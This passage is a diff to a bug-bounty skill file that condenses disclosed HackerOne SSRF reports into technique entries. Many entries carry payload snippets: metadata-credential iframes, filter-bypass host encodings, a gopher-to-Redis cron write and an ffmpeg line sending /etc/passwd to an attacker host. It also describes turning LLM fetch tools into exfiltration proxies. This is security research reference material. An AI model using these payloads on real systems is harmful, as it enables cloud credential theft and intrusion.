+Distilled from 153 publicly-disclosed H1 SSRF reports. Citations are `H1 #ID` + the methodology the report teaches.
 
-3. **HackerOne — SSRF in Analytics Reports (PDF generator → AWS metadata)** ([H1 #2262382](https://hackerone.com/reports/2262382) · [Writeup](https://osintteam.blog/25-000-ssrf-in-hackerones-analytics-reports-b9a5b3aa3d6e))
-    - Subclass: headless-browser SSRF (PDF generator) → AWS metadata SSRF (IMDSv1)
-    - Payload: injected `<iframe src="http://169.254.169.254/latest/meta-data/iam/security-credentials/">` into a template element rendered server-side; backend Ruby loop rendered the untrusted template HTML into PDF, reflecting IMDS response inside the rendered PDF / error message
-    - Root cause: unsanitised user-controlled template fragment reflected in PDF rendering pipeline; no IMDSv2 enforcement
-    - Year: 2023 — **$25,000** (CVSS 10.0 Critical)
+### Cloud metadata SSRF
+- **#2262382** — HackerOne Analytics PDF generator: `<iframe src="http://169.254.169.254/latest/meta-data/iam/security-credentials/">` in an unsanitised template fragment rendered into PDF; no IMDSv2 enforcement.
+- **#341876** — Shopify Exchange screenshotter → GCP metadata → kube-env Kubelet key → container RCE. Dialect: `/computeMetadata/v1beta1/` needs **no `Metadata-Flavor` header**; `?alt=json` forces `application/json` so screenshot sinks render it; `?recursive=true` dumps all attrs incl. `kube-env`; use `window.location=` (iframes are blocked by `X-Frame-Options`).
+- **#1369312** — Concrete CMS file-upload-from-URL DNS rebinding → AWS IAM keys; validation resolves once, download re-resolves without pinning.
+- **#1960765** — Reddit Matrix `preview_url` blind link-preview SSRF; internal port-scan via timing.
+- **#1623685 / #1624140** — `/api/v1/download-url?url=` full-read AWS metadata dir listing + `identity-credentials/ec2/security-credentials/ec2-instance` token theft.
+- **#326040** — Jira OAuth IconUriServlet `consumerUri` → AWS IMDS (CVE-2017-9506).
+- **#530974** — Snapchat Ads media import DNS rebinding + GCP v1beta1 `X-Google-Metadata-Request: True` header, `?alt=json` (SSH keys, service accounts exfil).
+- **#53088 / #50537** — Phabricator macro SSRF → AWS/OpenStack metadata; cURL error-code port oracle (56 open / 7 closed / 28 filtered).
+- **#128685** — `?url=` hit OpenStack metadata `169.254.169.254/meta-data` and `0x7f.1` hex short-form.
+- **#978823** — Topcoder `/api/proxy-post?url=` full AWS (ecsInstanceRole) credential read-back.
+- **#1608039** — Nextcloud `preventLocalAddress`: GCP `metadata.google.internal` + Alibaba `100.100.100.200` invisible to PHP `FILTER_FLAG_NO_PRIV_RANGE`/`NO_RES_RANGE`.
+- **#2301565** — H1 webhook Test request: public host 302 → `Location: http://[::ffff:a9fe:a9fe]` (compressed IPv6-mapped of 169.254.169.254) → AWS metadata.
+- **#1628102** — xAPI/LRS "LRS URL" config field; trailing `?` forces POST to `/latest/meta-data?` so IMDS answers packet; log-download turns blind fetcher into full-read.
 
-4. **Shopify Exchange — SSRF in screenshot service → GCP metadata → container root** ([H1 #341876](https://hackerone.com/reports/341876))
-    - Subclass: GCP metadata SSRF → SSRF-to-RCE chain
-    - Payload: created store on partners.shopify.com, edited `password.liquid` template to embed a request to `http://metadata.google.internal/computeMetadata/v1/` with `Metadata-Flavor: Google`, then triggered the Exchange screenshotting service to render the template server-side
-    - Root cause: screenshotter fetched user-controlled template with no metadata-host blocklist and no metadata-concealment proxy
-    - Year: 2018 — **$25,000** (canonical headless-browser → metadata)
+**DNS rebinding & TOCTOU**
+- **#541169** — GitLab UrlBlocker webhook 0-TTL alternating DNS reaches DO metadata.
+- **#632101** — GitLab webhook: DNS **resolution failure** skips rebinding defense; CNAME chain defeats cache pinning.
+- **#3393664** — Rocket.Chat link-preview hostname blocklist without resolved-IP validation (no-ip/servegame.com → private IP, single lookup no race).
+- **#925527** — Bitwarden icons: `0.0.0.0` → 127.0.0.1 and `169.254.0.0/16` gaps; wildcard `A .*.local.domain 0.0.0.0` FakeDns; TOCTOU double-resolution.
 
-5. **Concrete CMS — SSRF mitigation bypass via DNS rebinding → AWS IAM keys** ([H1 #1369312](https://hackerone.com/reports/1369312))
-    - Subclass: DNS rebinding SSRF → AWS metadata SSRF (IMDSv1)
-    - Payload: file-upload-from-URL feature; attacker DNS server alternated `A` records between `1.2.3.4` (public) and `169.254.169.254`; needed 2-3 requests to win the race between validation and fetch; final request retrieved IAM role credentials
-    - Root cause: validated hostname by resolving once; download path re-resolved DNS without pinning the validated IP
-    - Year: 2021 — fixed in 8.5.7 / 9.0.1
+**Protocol smuggling (SSRF → RCE / mail / DoS)**
+- **#441090** — GitLab `git://` scheme + CRLF injection into raw Redis → poison `system_hook_push` queue → `class_eval` reverse shell.
+- **#115748** — imgur libcurl wrappers (sftp/scp/ftp/dict/gopher/tftp/smtp/pop3/imap); 302 → `gopher://` + `%0A` newline SMTP spam; `tftp://` UDP injection; `ftp://` TARPIT DoS.
+- **#895696** — labs.data.gov route-hijack + gopher → SMTP `:25` mail send; port scan by timeout/status.
+- **#1547877** — Aiven Kafka Connect SSRF → internal **Jolokia JMX :6725 `jvmtiAgentLoad`** (SQLite-file-as-JVM-agent) → RCE.
+- **#776017** — Kubernetes StorageClass `resturl` half-blind SSRF; `#` fragment strips appended `/volumes` path; 302 converts POST→GET; CRLF HTTP-smuggling (Go <1.12); leak via `kubectl describe pvc`/events.
+- **#941178** — Kubernetes admission webhook `clientConfig.url`; apiserver follows 302 to metadata; `klog` verbosity=10 dumps full `Response Body:` to `kube-apiserver.INFO`.
+- **#809248** — GitLab shared-runner docker client follows redirects to attacker-controlled dockerd; first-byte + error-body response leak.
 
-6. **Yahoo Mail — Blind SSRF → Gopher → Redis RCE** ([Writeup](https://sirleeroyjenkins.medium.com/just-gopher-it-escalating-a-blind-ssrf-to-rce-for-15k-f5329a974530))
-    - Subclass: gopher protocol abuse → Redis SSRF → SSRF-to-RCE chain
-    - Payload: blind SSRF in Yahoo Mail backend reached via `gopher://internal-redis:6379/_*1%0d%0a$8%0d%0aflushall...SET stuff /var/spool/cron/root...BGSAVE` — wrote a cron via Redis to get command execution
-    - Root cause: gopher scheme not blocklisted; internal Redis unauthenticated on default port; SSRF target accepted 302 redirect from attacker host to `gopher://`
-    - Year: 2020 — **$15,000**
+**Redirect / allowlist dialects**
+- **#1086206** — checkout `address`/`company` billing form fields as URL sinks (WordPress admin-ajax payment).
+- **#228377** — Discourse markdown image 302 → `gopher://`/`ftp://` non-HTTP wrapper.
+- **#398641** — DuckDuckGo `/iu` allowlist = `str.contains(yimg.com)` — stuff into `?q=http://yimg.com/` query param.
+- **#643622** — oEmbed trust check = substring match; `https://1:@127.0.0.1:\@@@@w.youtube.com/@https://www.youtube.com/` (multi-`@` userinfo stuffing).
+- **#514224** — search.usa.gov `help_docs?url=` LF `%0A` allowlist bypass + empty-body path-existence oracle.
+- **#878779** — GitLab bundled Grafana URL-decoded `/avatar/:hash` → gravatar `d=` → i0.wp.com host-follow → arbitrary host (third-party open-redirect chain past strict allowlist).
+- **#855276** — GitLab `import_url` http.<url>.proxy **git-config injection** (`http://user@google.com/.proxy=http://proxy.aw.rs:8500`) → proxy-based SSRF.
+- **#310036** — DOD: forward proxy parses `Host: www.target:80@COLLAB` userinfo → connects to attacker, leaks internal IP/cookies/auth.
+- **#398799** — GitLab Jira `-jira/login/oauth/access_token` builds outbound URL from `Host` header → SSRF to internal IP:port.
+- **#1119224 / #1119228** — Exchange CVE-2021-26855 backend-selection headers `X-AnonResource-Backend` / `X-BEResource`.
+- **#1092230** — `*.fogbugz.com` allowlist + subdomain compromise (takeover/smuggling/cache-poison) → arbitrary `Kernel.Open` download.
 
-7. **Reddit Matrix — Blind SSRF in `preview_url` API** ([H1 #1960765](https://hackerone.com/reports/1960765))
-    - Subclass: link-preview SSRF (blind, internal port-scan via timing/response codes)
-    - Payload: `GET https://matrix.redditspace.com/_matrix/media/r0/preview_url/?url=http://10.0.0.0:80/` — varied internal IPs/ports; service names and IPs leaked through response differences before the fix
-    - Root cause: link-preview fetcher did not reject RFC1918 / link-local destinations; allowlist-by-scheme only
-    - Year: 2023 — **$6,000**
+**ffmpeg / media / image renderers**
+- **#115857 / #115978** — imgur ffmpeg m3u8 `concat:`/`subfile:` → **LFI** (read /etc/passwd); blind `concat:file:///etc/passwd|http://attacker/` file-existence oracle.
+- **#237381** — WordPress.com ffmpeg HLS concat local-file read via AVI **GAB2** subtitle chunk; dumped /etc/issue.
+- **#265050** — Rockstar emblem editor SVG `fill="url(...)"` paint-server rasterizer fetch.
+- **#409701** — Shopify logo SVG `xlink:href` conversion SSRF (read local, ftp, billion-laughs).
+- **#223203** — Shopify product image `.png` but `Content-Type: image/svg+xml`; `<image xlink:href>`; two-image file-presence-oracle; port scan all ports.
+- **#689245** — GitLab PlantUML `!include http://...` diagram-renderer SSRF.
+- **#206894** — Lyst iris image-classification ML endpoint `images:["http://127.0.0.1:8080/..."]` SSRF.
+- **#91816 / #247680** — imgur `/vidgif` video→GIF `url`/`source`/`video_url` SSRF; `%0A` gopher header injection.
+- **#1183472** — Apache Solr `masterUrl` (CVE-2021-27905) replication-fetch SSRF.
+- **#300513** — WebLogic UDDI `SearchPublicRegistries.jsp?operator=` (CVE-2014-4241).
 
-8. **Azure DevOps — SSRF in Service Hooks + DNS rebinding bypass in endpointproxy** ([Binary Security writeup](https://www.binarysecurity.no/posts/2025/01/finding-ssrfs-in-devops))
-    - Subclass: webhook URL field SSRF + DNS rebinding SSRF → Azure IMDS / managed identity
-    - Payload: configured service-hook webhook URL or `endpointproxy` URL parameter to attacker rebinding host; second resolution returned `169.254.169.254`; chained CRLF injection to set required `Metadata: true` header for Azure IMDS
-    - Root cause: validation-then-fetch with separate DNS lookups; CRLF in URL path injected headers needed by Azure IMDS
-    - Year: 2023-2024 — **$15,000 total** across 3 reports
+**Headless browser / PDF / screenshot**
+- **#1628209** — PDF form: `<iframe src=http://169.254.169.254/.../EC2CloudWatchRole>` injected into JSON `name` → IMDS token rendered into PDF.
+- **#1115139** — Print-Packing-Slip PDF `<iframe>` filtered, bypassed with `<svg><style><h1/>`; hits `kubernetes.default.svc/livez` (HTTPS-only internal DNS).
+- **#781295** — headless-Chrome-context SSRF → localhost:9222 DevTools remote-debugging port → dump every open tab.
+- **#783392** — lemlist headless-Chrome image-template preview; iframe `onload` + `a.click()` reload-count = open/closed port oracle.
+- **#3286945** — Grafana CVE-2025-4123: open redirect → malicious plugin → stored XSS → full-read SSRF via Image Renderer plugin.
+
+**Port-scan oracles (blind SSRF detection)**
+- **#243865** — phpMyAdmin "Replace add remote": `Unable to connect...` (closed) vs `Unknown mime-type` (open HTTP) vs `A valid response status line was not found` (open non-HTTP).
+- **#280511** — Infogram "Add JSON Data": open `Download failed` vs closed `Invalid data source`.
+- **#281950** — Infogram `/api/web_resource/url?q=`; open port → 200 + `<title>` in JSON, closed → 404.
+- **#50537** — Phabricator cURL codes 56/7/28; non-HTML read-back.
+- **#178184** — Twitter cards: `ChannelClosed` / `Page fetched successfully` / `Other errors` 3-state port oracle.
+- **#2015554** — getpocket "Add URL": `flush(response >3000 bytes)` open vs short closed.
+- **#738553** — Stripo `siteInfoLookup?url=` Content-Length 0 (closed) vs >0 (open).
+- **#1691501** — Moodle URL downloader: on fetch failure embeds the **entire upstream raw response** (headers + service banner) in the JSON error.
+- **#158016** — Instacart `list[remote_image_url]` "wrong status line: `SSH-2.0-OpenSSH_6.6...`" banner leak.
+- **#1736390 / #1741525 / #1746582** — Nextcloud Mail IMAP/SMTP/Sieve host:port SSRF; response-time `<100ms closed / >5s open`; set `sslMode:"none"`.
+- **#16571** — RelateIQ GWT-RPC `validateOffice365Account`: open 504 vs "Unable to connect" (closed).
+- **#301924** — GitLab webhook: `Hook executed successfully but returned HTTP 404 ...nginx/1.12.1` (open, banner) vs `Hook execution failed: Failed to open TCP connection` (closed).
+- **#287245** — Ruby `Resolv.getaddresses` returns empty `[]` for encoded hostnames → `ips.any?` vacuously passes.
+
+**Host-header / header-driven SSRF**
+- **#398799** — GitLab (see protocol section).
+- **#310036** — DOD BlueCoat forward proxy `Host: www.target:80@COLLAB` (see Redirect section).
+
+**Two-stage oEmbed**
+- **#793704** — Ghost `/ghost/api/v3/admin/oembed/?url=&type=embed` re-fetches discovered `<link type=application/json+oembed href=...>` with no validation on hop 2.
+- **#879803** — Ghost oEmbed localhost-filter bypass via `localtest.me`, `*.127.0.0.1.nip.io`, `127.0.0.x` other than .1, public domains redirecting to 127.0.0.x.
+
+**Misc surfaces & param dialects**
+- **#1004847** — WordPress `xmlrpc.php` pingback verification fetches attacker URL (grabify) — unauthenticated blind SSRF + DDoS amplifier.
+- **#1864188** — GraphQL `allTicks` query `source` arg is a full URL → blind GET SSRF (ticker/exchange data-source args).
+- **#222667** — Nextcloud admin SMTP server-address field: distinct hints per host state (`not on same network segment` vs `address not exists/port closed` vs success) — host-state oracle.
+- **#2300358** — indrive `/api/file-storage?url=` full-read SSRF (`Content-Disposition: attachment` + body echoed); istio-envoy/CloudFront fingerprint.
+- **#3165242** — Lichess `/game/export/[GAME_ID]?players=` — semantically harmless-looking param passed straight to `ws.url().get()`; read source to find masked URL params.
+
+**Coverage — additional corpus reports (technique already distilled above)**
+These corpus reports reinforce the classes above; cited for completeness (H1 #ID only).
+- **#1115139** (PDF iframe bypass, k8s label `kubernetes.default.svc`), **#1220688 / #1023920** (chat-widget paste-URL SSRF), **#1055823** (custom HTTP integration → AWS IMDS full read), **#1057531** (Tumblr `url_info?url=` blind timing scan), **#14127** (Slack avatar `url=` + libcurl wrappers + version disclosure), **#1544133** (AKS metrics-server 30x → Bearer-token leak), **#222667** (Nextcloud SMTP server-address oracle), **#2300358** (indrive full-read), **#287496** (Infogram `?q=` redirect to `0:6000`), **#288950** (`0.0.0.0` missing from `private_address_check` gem), **#2932960** (Stripo export `webhookUrl` blind + header control), **#3165242** (Lichess `players`), **#374818** (rompager `?ip=` curl sink), **#382612** (Shopify metadata-proxy blocks v1beta1 — defense confirmation), **#386292** (Slack event-sub `[::]`), **#395521** (DuckDuckGo `image_host` → AWS metadata), **#427835** (Nextcloud calendar `proxy?url=`), **#482634** (DNN `ImageHandler.ashx?mode=file&url=`), **#642675** (Infogram `[0:0:0:0:0:ffff:127.0.0.1]`), **#67377** (Shopify `image[src]` validate-then-redirect RTT scan), **#709951** (GitLab FogBugz-import integration URL), **#736867** (Nextcloud `[0:0:0:0:0:ffff:127.0.0.1]`), **#754025** (Stripo ActiveCampaign export API-URL field), **#786956** (Uppy companion `/get` → DO metadata), **#850114** (Phabricator `notification.servers` admin config), **#863221** (Concrete5 `0177.0.0.1` octal), **#891270** (Uppy tinyurl redirect → DO metadata), **#913276** (Bitwarden icons `spoofed.burpcollaborator.net` → 127.0.0.1), **#996273** (US Navy `source` param `fetch(ngrok)` server-side JS).
+
+**Not distilled (no actionable technique)**
+- **#1712240** — invalid/non-SSRF (static-asset Referer change, no outbound request).
+- **#3791168** — empty report template, no payload/endpoint to distill.
+- **#381129** — Slack `[::]` rebinding derivative of #61312, no new dialect.
+- **#3383079** — Rocket.Chat oEmbed redirect-destination unvalidated — already root cause #2 / Redirect section.
+
+**Windows / CVE library bugs**
+- **#2585385 / #2612028** — Apache Windows `\\host\share` UNC resolution → NTLM hash leak to attacker host (CVE fixed 2.4.60, `UNCList`).
+- **#1663788** — Node undici redirect-following SSRF (redirect to `file://`/internal).
+- **#2429894** — libuv `uv__idna_toascii` IDNA/punycode parser divergence (GHSA-f74f-cvh7-c6q6).
+- **#3366484** — curl `ipfs://` host CID `%2F` traversal → local gateway admin API (`/api/v0/shutdown`).
+- **#3484431** — libcurl custom-header CRLF injection; injected header persists across redirects (request smuggling into cache/internal server).
+- **#3634400** — `ssrf_filter` Ruby gem: NAT64 local-use prefix `64:ff9b:1::/48` unblocked vs `64:ff9b::/96` (RFC 6052).
+- **#61312** — Slack bare IPv6 `[::]` blocklist bypass (reaches all-interface services); SMTP/SSH/Squid banners returned.
+- **#2552179** — curl Best-Fit codepage conversion `http://¹²7.0.0.1` → 127.0.0.1 on CJK-locale systems.
+- **#2493548** — curl `[::ffff:0127.000.0.1]` octal/zero-padded IPv4-mapped IPv6 → 127.0.0.1 (curl ≤ 8.7.1).
+- **#2814750** — curl IPv6 zone-identifier stripping `[fe80::1%25eth0]` → default-interface connect (libcurl vs Go/Python divergence).
+- **#704621** — curl vs whatwg-url backslash host-split discrepancy (`google.com:80\@yahoo.com`).
+- **#1702864** — enclosed-alphanumeric `⑯⑨。②⑤④。⑯⑨｡②⑤④` → 169.254.169.254 bypasses `FILTER_VALIDATE_IP`+IpUtils.
+
+**Referrer / email / webhook configured-fetch**
+- **#243277** — Mixmax webhook SSRF to EC2 metadata; absence-of-failure-email as open oracle; `mac/` dir listing.
+- **#1890719 / #406387** — WordPress/Liferay XML-RPC `pingback.ping` unauthenticated SSRF + fault-code oracle.
+- **#3608558** — phpBB Web Push `/user/push/subscribe` `endpoint` field → blind POST SSRF.
+- **#411865** — Chaturbate `/notifications/update_push` web-push `endpoint` forwards `Authorization`/`Encryption` headers to attacker.
+- **#374737** — Sentry-style store endpoint fetches stacktrace `filename` server-side (source scraping).
+- **#1018568** — phpBB Jabber admin settings host:port SSRF (server banner in panel vs "Connection refused").
+- **#145524** — Nextcloud federation trusted-servers `url=` SSRF; `Client error response` vs `cURL error 7` oracle.
+- **#213358** — apps.nextcloud.com "Download Link" field SSRF; port oracle via error text.
+- **#369451** — GitLab CI re-run bypass: metadata reachable on the SECOND run, first run protected.
+- **#110801 / #187520** — WordPress `press-this.php?u=` scrape SSRF; GET-triggered via `<img src>`; userinfo redirect → internal `Authorization`.
+- **#1364797** — CMS "upload from remote URL": PATH_INFO extension-whitelist bypass `/index.php/test.png`; fetched file saved → attacker-downloadable.
+- **#1595006** — Nextcloud Mail vendor `css_optimiser.php?url=` SSRF + remote CSS written to `temp/` → LFI→RFI chain.
+- **#1241149** — Acronis Summit `/login/wl?bzIframeUrl=` SSO iframe-URL fetch → AWS metadata readback.
+- **#1220688 / #1023920** — chat-widget pasted-URL fetch SSRF (OOB confirm).
+- **#207477** — absolute-URI request-line SSRF (no Host header) → port scan via 503 vs Timeout.
+- **#1832494** — POST `{"data":{"url":...}}` probe endpoint: `Invalid Postback URL` (closed) vs Python error text (open); leaks `sentry-trace`/`uber-trace-id`.
+- **#1379080** — Keycloak OIDC `request_uri` SSRF (CVE-2020-10770).
+- **#236301** — Mixmax career form `<img src>` fields fetched via Google Image Proxy (UA `(via ggpht.com GoogleImageProxy)`).
+- **#423437** — Shopify Ruby SDK `port: '@127.0.0.1/?'` re-parse hijacks OAuth `request_token` host.
+- **#746541** — HTML/SVG file-upload rendered server-side → `<iframe src="file://...">` local file read.
+- **#826361** — GitLab import `remote_attachment_url` + `remote_attachment_request_header` (sets `Metadata-Flavor: Google`).
+- **#191216** — GitLab repo-import-from-URL SSRF (`GET /info/refs?service=git-upload-pack` smart-HTTP).
+- **#3176157** — Burp MCP server (127.0.0.1:9876) no Origin check → DNS rebinding → internal SSRF proxy + `get_proxy_http_history` theft.
+- **#1300585** — Elastic fleet-status synthetic monitor `?url=` structured open/closed oracle (WARNING vs FAILURE).
+- **#358119** — DuckDuckGo `?image_host=` image-proxy SSRF (only scheme whitelisted); view-source for rendered internal UIs.
+- **#508459** — Omise webhook 303 See Other bypass (policy blocks 301/302, follows 303 → AWS metadata).
+- **#382048** — SSRF triggered by URL in the `#` fragment of a help/manual page.
 
 ---
 
@@ -517,8 +862,11 @@ This gate prevents false positives, hallucinated impact, and non-reproducible fi
 ## Related Skills & Chains
 
 - **`cloud-iam-deep`** — SSRF is the canonical entry to cloud metadata service. Chain primitive: SSRF → IMDSv1 token theft → `cloud-iam-deep` privilege escalation reaches `iam:CreateUser` / `sts:AssumeRole` on cross-account roles.
+- **`hunt-rce`** — Internal Redis/Memcached are unauthenticated by default and reachable via `gopher://`, `git://` + CRLF, or IPFS gateway API. Chain primitive: SSRF + Gopher/git-CRLF → internal Redis `CONFIG SET dir` → RCE via cron / SSH authorized_keys write (#441090); or SSRF → internal Jolokia JMX `jvmtiAgentLoad` → JVM-agent RCE (#1547877).
+- **`hunt-ssti` / `hunt-xxe`** — Template/XML renderers that fetch remote URLs server-side are SSRF sinks too (PlantUML `!include`, SVG `fill=url()`/`xlink:href`, XXE external entities). Shared surface: "render untrusted structured content". See #689245, #265050, #409701, #742808.
+- **`hunt-xss`** — Headless/PDF sinks that execute attacker JS make XSS ≈ SSRF: `<iframe>`, `fetch`, `window.location` reach internal+metadata (#341876, #1115139). Chain primitive: stored XSS in a render-on-server feature → full-read SSRF.
 - **`hunt-llm-ai`** — LLMs with fetch_url tools become SSRF proxies bypassing network egress controls. Chain primitive: LLM tool-use (fetch_url) + SSRF → attacker URL exfils chat history and IMDS token from the LLM container.
-- **`hunt-rce`** — Internal Redis/Memcached are unauthenticated by default and reachable via gopher://. Chain primitive: SSRF + Gopher → internal Redis `CONFIG SET dir` + RCE via cron / SSH authorized_keys write.
 - **`hunt-cloud-misconfig`** — Internal-only buckets/APIs become reachable through SSRF egress. Chain primitive: SSRF + DNS rebinding → SSRF-protected-endpoint bypass → internal /admin or private S3 bucket read.
-- **`security-arsenal`** — Load the SSRF IP Bypass Table (11 techniques: decimal IP, IPv6 mapped, octal, suffix dot, DNS rebinding, redirect chain, etc.) before testing filters.
+- **`hunt-host-header` / `hunt-http-smuggling`** — Host-header-driven outbound URLs (#398799, #310036) and CRLF header injection in HTTP clients (#3484431) overlap with header-injection and smuggling hunting.
+- **`security-arsenal`** — Load the SSRF IP Bypass Table (11 techniques: decimal IP, IPv6 mapped, octal, suffix dot, NAT64 prefixes, DNS rebinding, redirect chain, etc.) before testing filters.
 - **`triage-validation`** — Apply the OOB-Or-It-Didn't-Happen gate: every blind SSRF claim requires a Burp Collaborator hit with a unique marker before report submission.
